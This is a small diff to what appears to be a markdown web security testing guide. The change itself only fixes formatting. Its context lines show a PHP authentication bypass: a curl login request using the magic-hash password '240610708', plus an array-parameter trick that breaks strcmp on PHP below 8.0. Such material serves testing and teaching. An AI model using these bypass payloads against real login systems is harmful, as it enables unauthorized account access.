@@ -230,7 +230,9 @@ login?pass[]=x → 302/session   (PHP < 8.0: strcmp/… == 0 becomes NULL==0)
 curl -s -X POST "$URL/login" -d "user=victim&pass=240610708"
 # expected_status: 2xx/302 AND expected_match: session cookie or success marker
 # baseline the legit-fail response first; the bypass must differ AND succeed
-```---
+```
+
+---
 
 ## Common Root Causes
 
